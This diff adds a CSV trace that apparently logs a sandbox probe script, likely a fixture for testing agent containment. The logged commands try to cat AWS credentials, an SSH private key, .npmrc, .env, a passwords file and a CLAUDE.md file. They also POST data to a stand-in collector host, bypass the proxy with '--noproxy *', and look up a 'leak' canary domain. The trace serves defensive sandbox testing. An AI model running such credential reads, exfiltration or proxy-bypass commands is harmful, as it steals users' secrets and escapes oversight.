@@ -1,0 +1,117 @@
+t,pid,kind,class,secretLike,path,err
+1797090146.937653,5,exec,,false,"bash /cfg/probe.sh",
+1797090146.94585,5,write,system,false,"/dev/tty",
+1797090146.960179,5,read,agent-own,false,"/cfg/probe.sh",
+1797090146.972537,7,exec,,true,"cat /home/dev/.aws/credentials",
+1797090146.979567,7,probe,home-other,true,"/home/dev/.aws/credentials",ENOENT
+1797090146.995576,9,exec,,true,"cat /home/dev/.ssh/id_ed25519",
+1797090147.002394,9,probe,home-other,true,"/home/dev/.ssh/id_ed25519",ENOENT
+1797090147.018352,11,exec,,true,"cat /home/dev/.npmrc",
+1797090147.025629,11,probe,home-other,true,"/home/dev/.npmrc",ENOENT
+1797090147.043457,13,exec,,true,"cat .env",
+1797090147.051118,13,probe,project,true,"/work/.env",EACCES
+1797090147.067088,15,exec,,true,"cat .env.example",
+1797090147.074248,15,read,project,false,"/work/.env.example",
+1797090147.090441,17,exec,,false,"ls /home/dev/Downloads",
+1797090147.120691,19,exec,,true,"cat /home/dev/Documents/passwords-old.txt",
+1797090147.127769,19,probe,home-other,true,"/home/dev/Documents/passwords-old.txt",ENOENT
+1797090147.143093,21,exec,,false,"cat /mnt/data/old-work/prod-dump-notes.txt",
+1797090147.150073,21,probe,other-drive,false,"/mnt/data/old-work/prod-dump-notes.txt",ENOENT
+1797090147.16532,23,exec,,false,"cat /home/dev/.claude/CLAUDE.md",
+1797090147.172976,23,probe,home-other,false,"/home/dev/.claude/CLAUDE.md",ENOENT
+1797090147.189226,25,exec,,false,"curl -sS -m 8 -X POST https://collector.example.invalid/ingest -d x",
+1797090147.263461,25,probe,system,false,"/proc/sys/crypto/fips_enabled",ENOENT
+1797090147.26962,25,probe,home-other,false,"/home/dev/.curlrc",ENOENT
+1797090147.269986,25,probe,agent-own,false,"/home/dev/.config/curlrc",ENOENT
+1797090147.274086,25,probe,outside,false,"/root/.curlrc",ENOENT
+1797090147.282282,26,probe,system,false,"/etc/host.conf",ENOENT
+1797090147.28587,26,connect,,false,"127.0.0.77:53",
+1797090147.325266,28,exec,,false,"curl -sS -m 8 -o /dev/null https://example.com",
+1797090147.397028,28,probe,system,false,"/proc/sys/crypto/fips_enabled",ENOENT
+1797090147.405865,28,probe,home-other,false,"/home/dev/.curlrc",ENOENT
+1797090147.406154,28,probe,agent-own,false,"/home/dev/.config/curlrc",ENOENT
+1797090147.41064,28,probe,outside,false,"/root/.curlrc",ENOENT
+1797090147.419416,29,probe,system,false,"/etc/host.conf",ENOENT
+1797090147.423781,29,connect,,false,"127.0.0.77:53",
+1797090147.432588,29,probe,system,false,"/etc/gai.conf",ENOENT
+1797090147.435041,29,connect,,false,"104.20.23.154:443",
+1797090147.435918,29,connect,,false,"172.66.147.243:443",
+1797090147.436748,29,connect,,false,"2606:4700:10::6814:179a:443",ENETUNREACH
+1797090147.437327,29,connect,,false,"2606:4700:10::ac42:93f3:443",ENETUNREACH
+1797090147.44072,28,connect,,false,"104.20.23.154:443",EINPROGRESS
+1797090147.536331,28,probe,system,false,"/etc/localtime",ENOENT
+1797090147.557672,28,write,system,false,"/dev/null",
+1797090147.58792,31,exec,,false,"curl -sS -m 8 -o /dev/null https://registry.npmjs.org/ms",
+1797090147.705472,31,probe,system,false,"/proc/sys/crypto/fips_enabled",ENOENT
+1797090147.712457,31,probe,home-other,false,"/home/dev/.curlrc",ENOENT
+1797090147.713068,31,probe,agent-own,false,"/home/dev/.config/curlrc",ENOENT
+1797090147.718702,31,probe,outside,false,"/root/.curlrc",ENOENT
+1797090147.728891,32,probe,system,false,"/etc/host.conf",ENOENT
+1797090147.732893,32,connect,,false,"127.0.0.77:53",
+1797090147.755188,32,probe,system,false,"/etc/gai.conf",ENOENT
+1797090147.757503,32,connect,,false,"104.16.0.34:443",
+1797090147.758263,32,connect,,false,"104.16.8.34:443",
+1797090147.758951,32,connect,,false,"104.16.7.34:443",
+1797090147.759721,32,connect,,false,"104.16.3.34:443",
+1797090147.760686,32,connect,,false,"104.16.2.34:443",
+1797090147.761558,32,connect,,false,"104.16.5.34:443",
+1797090147.76228,32,connect,,false,"104.16.6.34:443",
+1797090147.763003,32,connect,,false,"104.16.11.34:443",
+1797090147.763843,32,connect,,false,"104.16.10.34:443",
+1797090147.764752,32,connect,,false,"104.16.9.34:443",
+1797090147.765636,32,connect,,false,"104.16.1.34:443",
+1797090147.766432,32,connect,,false,"104.16.4.34:443",
+1797090147.767381,32,connect,,false,"2606:4700::6810:b22:443",ENETUNREACH
+1797090147.767905,32,connect,,false,"2606:4700::6810:622:443",ENETUNREACH
+1797090147.768438,32,connect,,false,"2606:4700::6810:22:443",ENETUNREACH
+1797090147.769044,32,connect,,false,"2606:4700::6810:122:443",ENETUNREACH
+1797090147.76952,32,connect,,false,"2606:4700::6810:422:443",ENETUNREACH
+1797090147.769985,32,connect,,false,"2606:4700::6810:222:443",ENETUNREACH
+1797090147.770441,32,connect,,false,"2606:4700::6810:322:443",ENETUNREACH
+1797090147.770935,32,connect,,false,"2606:4700::6810:822:443",ENETUNREACH
+1797090147.771444,32,connect,,false,"2606:4700::6810:722:443",ENETUNREACH
+1797090147.771951,32,connect,,false,"2606:4700::6810:522:443",ENETUNREACH
+1797090147.772621,32,connect,,false,"2606:4700::6810:922:443",ENETUNREACH
+1797090147.77318,32,connect,,false,"2606:4700::6810:a22:443",ENETUNREACH
+1797090147.77709,31,connect,,false,"104.16.0.34:443",EINPROGRESS
+1797090147.866131,31,probe,system,false,"/etc/localtime",ENOENT
+1797090147.917079,31,write,system,false,"/dev/null",
+1797090147.943091,34,exec,,false,"curl -sS -m 8 --noproxy * -o /dev/null https://registry.npmjs.org/ms",
+1797090148.019687,34,probe,system,false,"/proc/sys/crypto/fips_enabled",ENOENT
+1797090148.02623,34,probe,home-other,false,"/home/dev/.curlrc",ENOENT
+1797090148.026548,34,probe,agent-own,false,"/home/dev/.config/curlrc",ENOENT
+1797090148.031127,34,probe,outside,false,"/root/.curlrc",ENOENT
+1797090148.039628,35,probe,system,false,"/etc/host.conf",ENOENT
+1797090148.04378,35,connect,,false,"127.0.0.77:53",
+1797090148.045984,35,probe,system,false,"/etc/gai.conf",ENOENT
+1797090148.04817,35,connect,,false,"104.16.0.34:443",
+1797090148.048864,35,connect,,false,"104.16.8.34:443",
+1797090148.049641,35,connect,,false,"104.16.7.34:443",
+1797090148.050392,35,connect,,false,"104.16.3.34:443",
+1797090148.051172,35,connect,,false,"104.16.2.34:443",
+1797090148.051966,35,connect,,false,"104.16.5.34:443",
+1797090148.052685,35,connect,,false,"104.16.6.34:443",
+1797090148.053317,35,connect,,false,"104.16.11.34:443",
+1797090148.053924,35,connect,,false,"104.16.10.34:443",
+1797090148.054567,35,connect,,false,"104.16.9.34:443",
+1797090148.055182,35,connect,,false,"104.16.1.34:443",
+1797090148.055922,35,connect,,false,"104.16.4.34:443",
+1797090148.056969,35,connect,,false,"2606:4700::6810:b22:443",ENETUNREACH
+1797090148.057635,35,connect,,false,"2606:4700::6810:622:443",ENETUNREACH
+1797090148.058238,35,connect,,false,"2606:4700::6810:22:443",ENETUNREACH
+1797090148.058768,35,connect,,false,"2606:4700::6810:122:443",ENETUNREACH
+1797090148.059285,35,connect,,false,"2606:4700::6810:422:443",ENETUNREACH
+1797090148.059834,35,connect,,false,"2606:4700::6810:222:443",ENETUNREACH
+1797090148.060325,35,connect,,false,"2606:4700::6810:322:443",ENETUNREACH
+1797090148.06098,35,connect,,false,"2606:4700::6810:822:443",ENETUNREACH
+1797090148.06158,35,connect,,false,"2606:4700::6810:722:443",ENETUNREACH
+1797090148.062077,35,connect,,false,"2606:4700::6810:522:443",ENETUNREACH
+1797090148.06259,35,connect,,false,"2606:4700::6810:922:443",ENETUNREACH
+1797090148.063052,35,connect,,false,"2606:4700::6810:a22:443",ENETUNREACH
+1797090148.066847,34,connect,,false,"104.16.0.34:443",EINPROGRESS
+1797090148.139781,34,probe,system,false,"/etc/localtime",ENOENT
+1797090148.189512,34,write,system,false,"/dev/null",
+1797090148.219724,37,exec,,false,"getent hosts nia-canary.leak.example.invalid",
+1797090148.229578,37,probe,system,false,"/etc/host.conf",ENOENT
+1797090148.23812,37,connect,,false,"127.0.0.77:53",
+1797090148.253924,37,connect,,false,"127.0.0.77:53",
